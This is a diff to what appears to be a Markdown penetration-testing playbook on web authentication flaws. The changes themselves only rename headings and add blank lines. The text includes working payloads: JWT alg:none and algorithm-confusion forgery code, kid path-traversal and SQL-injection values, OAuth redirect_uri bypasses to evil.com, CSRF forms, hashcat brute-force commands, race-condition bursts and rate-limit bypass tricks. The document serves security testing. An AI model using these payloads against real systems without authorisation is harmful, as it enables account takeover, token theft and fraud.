@@ -22,21 +22,24 @@ Covers JWT forgery, OAuth flow exploitation, CSRF, session fixation, authenticat
 
 **Reference:** `references/jwt_signature_bypass.md` (CWE-347, CRITICAL)
 
-### Detection Indicators
+### JWT Detection Indicators
+
 - `Authorization: Bearer <base64>.<base64>.<base64>` in requests
 - `/.well-known/jwks.json` publicly accessible
 - `kid`, `jku`, `jwk`, `x5u` present in JWT header
 - Short or common HMAC secret (testable offline)
 
-### Attack Sequence
+### JWT Attack Sequence
 
 **Step 1 - Decode and inspect:**
+
 ```bash
 echo "$JWT" | cut -d. -f1 | base64 -d 2>/dev/null
 # Check alg, kid, jku, jwk fields
 ```
 
 **Step 2 - alg:none attack (try all case variants):**
+
 ```python
 import base64, json
 def b64(o): return base64.urlsafe_b64encode(json.dumps(o, separators=(',',':')).encode()).rstrip(b'=').decode()
@@ -45,9 +48,11 @@ for alg in ["none", "None", "NONE", "nOnE"]:
     p = b64({"sub": "1", "role": "admin"})
     print(f"{h}.{p}.")
 ```
+
 Send each variant to authenticated endpoints. If 200 with privileged data, confirmed.
 
 **Step 3 - Algorithm confusion (RS256 to HS256):**
+
 1. Fetch public key from `/.well-known/jwks.json` or TLS certificate
 2. Sign token with HS256 using the RSA public key PEM as the HMAC secret
 3. If the server trusts the `alg` header, it validates the HMAC with its own public key
@@ -59,6 +64,7 @@ sig = base64.urlsafe_b64encode(hmac.new(secret, f"{h}.{p}".encode(), hashlib.sha
 ```
 
 **Step 4 - kid injection:**
+
 ```text
 {"alg":"HS256","kid":"../../../../dev/null"}      # sign with empty string
 {"alg":"HS256","kid":"' UNION SELECT 'secret'-- -"}  # SQLi in kid
@@ -66,16 +72,19 @@ sig = base64.urlsafe_b64encode(hmac.new(secret, f"{h}.{p}".encode(), hashlib.sha
 ```
 
 **Step 5 - JWK/JKU injection:**
+
 - Embed attacker-controlled RSA key in `jwk` header claim
 - Set `jku` to attacker JWKS URL; monitor for server-side fetch (Collaborator/interactsh)
 
 **Step 6 - HMAC brute force (weak secrets):**
+
 ```bash
 hashcat -a 0 -m 16500 jwt.txt rockyou.txt
 python3 jwt_tool.py $TOKEN -C -d jwt-secrets.txt
 ```
 
 ### Validation
+
 - Confirm with 200 response containing authenticated/privileged data
 - False positive: WAF/CDN rejects before backend; expired test token; endpoint requires no auth
 
@@ -85,16 +94,18 @@ python3 jwt_tool.py $TOKEN -C -d jwt-secrets.txt
 
 **Reference:** `references/oauth_misconfiguration.md` (CWE-352, CRITICAL)
 
-### Detection Indicators
+### OAuth Detection Indicators
+
 - `state` parameter missing or static in authorization requests
 - `redirect_uri` accepts variations (subdomain, path traversal, userinfo)
 - `response_type=token` (implicit flow) enabled
 - Authorization code reusable or not bound to PKCE
 - `.well-known/openid-configuration` exposes permissive config
 
-### Attack Sequence
+### OAuth Attack Sequence
 
 **Step 1 - redirect_uri bypass (try all variants):**
+
 ```text
 redirect_uri=https://target.com.evil.com/cb
 redirect_uri=https://evil.com/cb
@@ -108,6 +119,7 @@ redirect_uri=https://tаrget.com/cb              # IDN homograph (Cyrillic 'а')
 
 **Step 2 - CSRF via missing state:**
 Remove `state` from authorization URL. If the flow completes, login CSRF is possible:
+
 ```html
 <form action="https://target.com/oauth/authorize" method="GET">
   <input name="client_id" value="app">
@@ -130,6 +142,7 @@ Request `response_type=token` - if the server returns access_token in URL fragme
 Find an open redirect on the trusted domain, then chain it as the redirect_uri to exfiltrate codes/tokens.
 
 ### Escalation Chains (from HackerOne reports)
+
 - redirect_uri bypass + code theft = account takeover (Shopify #740989, 527 upvotes)
 - Open redirect + OAuth = token theft (Uber #202781, 427 upvotes)
 - Referer leakage from callback page = code theft (Rockstar #488269, 200 upvotes)
@@ -142,7 +155,8 @@ Find an open redirect on the trusted domain, then chain it as the redirect_uri t
 
 **Reference:** `references/csrf.md` (CWE-352, HIGH)
 
-### Detection Indicators
+### CSRF Detection Indicators
+
 - State-changing endpoints accept POST without anti-CSRF token
 - No `SameSite` attribute on session cookies
 - No `Origin`/`Referer` validation
@@ -151,6 +165,7 @@ Find an open redirect on the trusted domain, then chain it as the redirect_uri t
 ### Attack Variants
 
 **Classic form CSRF:**
+
 ```html
 <form action="https://target.com/api/email" method="POST">
   <input type="hidden" name="email" value="attacker@evil.com">
@@ -159,6 +174,7 @@ Find an open redirect on the trusted domain, then chain it as the redirect_uri t
 ```
 
 **JSON CSRF (text/plain enctype):**
+
 ```html
 <form action="https://target.com/api/user" method="POST" enctype="text/plain">
   <input name='{"email":"attacker@evil.com","x":"' value='"}'>
@@ -167,11 +183,13 @@ Find an open redirect on the trusted domain, then chain it as the redirect_uri t
 ```
 
 **GET state-changing:**
+
 ```html
 <img src="https://target.com/api/delete?id=123">
 ```
 
 ### Token Bypass Techniques
+
 - Remove token entirely; submit without it
 - Use token from different session (not session-bound)
 - Submit empty token value
@@ -187,6 +205,7 @@ Find an open redirect on the trusted domain, then chain it as the redirect_uri t
 ### Tests to Run
 
 **Account enumeration:**
+
 ```bash
 # Compare responses for valid vs invalid user
 curl -s -w '\n%{http_code} %{time_total}' -X POST "$TARGET/api/auth/login" \
@@ -197,6 +216,7 @@ curl -s -w '\n%{http_code} %{time_total}' -X POST "$TARGET/api/auth/login" \
 ```
 
 **Session fixation:**
+
 ```bash
 # Get pre-auth session, login with it, check if session ID changes
 curl -c - "$TARGET/login"               # note session ID
@@ -205,6 +225,7 @@ curl -b 'SESSION=<pre-auth>' -X POST "$TARGET/login" -d '...'
 ```
 
 **Password reset token exposure:**
+
 ```bash
 curl -X POST "$TARGET/api/forgot-password" -d '{"email":"test@x.com"}'
 # If response body contains the reset token = critical exposure
@@ -216,12 +237,14 @@ curl -X POST "$TARGET/api/forgot-password" -d '{"email":"test@x.com"}'
 
 **Reference:** `references/race_condition.md` (CWE-362, HIGH)
 
-### Detection Indicators
+### Race Detection Indicators
+
 - Transactional endpoints (redeem coupon, transfer funds, apply discount)
 - Single-use actions (vote, invite, password reset)
 - Rate-limited endpoints (potential bypass via concurrent requests)
 
 ### Attack Technique
+
 ```bash
 # Burst 10-20 concurrent requests to a single-use endpoint
 for i in $(seq 1 20); do
@@ -233,6 +256,7 @@ wait
 ```
 
 **Analysis:**
+
 - Multiple 200s with different response bodies = success duplication (confirmed)
 - Same `X-RateLimit-Remaining` across burst = rate limit bypass
 - Mix of 200 + 409/429 = TOCTOU window exists but partially guarded
@@ -240,6 +264,7 @@ wait
 For precision, use HTTP/2 single-packet attack (Turbo Intruder) to send all requests in one TCP packet, eliminating network jitter.
 
 ### High-Value Targets
+
 - Coupon/voucher redemption
 - Fund transfers and balance operations
 - OTP/2FA verification (exhaust 4-6 digit codes)
@@ -253,6 +278,7 @@ For precision, use HTTP/2 single-packet attack (Turbo Intruder) to send all requ
 **Reference:** `references/rate_limit_missing.md` (CWE-307, HIGH)
 
 ### Detection Test
+
 ```bash
 for i in $(seq 1 30); do
   curl -s -o /dev/null -w '%{http_code} ' -X POST "$TARGET/api/auth/login" \
@@ -263,6 +289,7 @@ done
 ```
 
 ### Bypass Techniques When Rate Limiting Exists
+
 - Rotate source IP via proxies
 - Add `X-Forwarded-For`, `X-Real-IP`, `X-Originating-IP` with varying IPs
 - Change case of endpoint path (`/Login` vs `/login`)
@@ -278,6 +305,7 @@ done
 **Reference:** `references/clerk_misconfiguration.md` (CWE-200, HIGH)
 
 ### Detection
+
 ```bash
 # Check for test keys in page source
 curl -s "$TARGET" | grep -oP 'pk_test_[A-Za-z0-9]+'
@@ -293,6 +321,7 @@ curl -X POST "https://$CLERK_DOMAIN/v1/client/sign_ins" \
 ```
 
 ### Key Issues
+
 - `pk_test_` in production: connects to dev environment with relaxed security
 - `/v1/environment` exposes full auth configuration
 - Sign-in endpoint allows user enumeration via response differences
